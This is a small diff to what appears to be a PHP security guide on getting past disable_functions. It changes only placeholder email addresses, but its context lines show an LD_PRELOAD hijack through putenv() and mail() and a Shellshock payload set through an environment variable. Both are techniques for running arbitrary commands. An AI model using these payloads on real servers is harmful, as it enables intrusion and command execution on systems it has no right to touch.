@@ -13,7 +13,7 @@ When `system()`, `exec()`, `shell_exec()`, `passthru()`, `popen()`, `proc_open()
 // 2. Set LD_PRELOAD to point to it
 putenv("LD_PRELOAD=/tmp/evil.so");
 // 3. Trigger external process (mail() calls sendmail)
-mail("<EMAIL-REDACTED>", "", "");
+mail("a@b.com", "", "");
 // The .so's constructor runs with shell access
 ```
 
@@ -22,7 +22,7 @@ mail("<EMAIL-REDACTED>", "", "");
 ```php
 // If bash is vulnerable to Shellshock:
 putenv("PHP_LOL=() { :; }; /usr/bin/id > /tmp/out");
-mail("<EMAIL-REDACTED>", "", "");
+mail("a@b.com", "", "");
 // Bash processes the function definition and runs the trailing command
 ```
 
@@ -299,7 +299,7 @@ When an application allows setting or influencing environment variables, several
 ```php
 // When putenv() is not disabled and mail() is available:
 putenv("LD_PRELOAD=/tmp/evil.so");
-mail("<EMAIL-REDACTED>","","","");
+mail("a@b.com","","","");
 // mail() invokes sendmail → loads evil.so → constructor executes arbitrary code
 ```
 
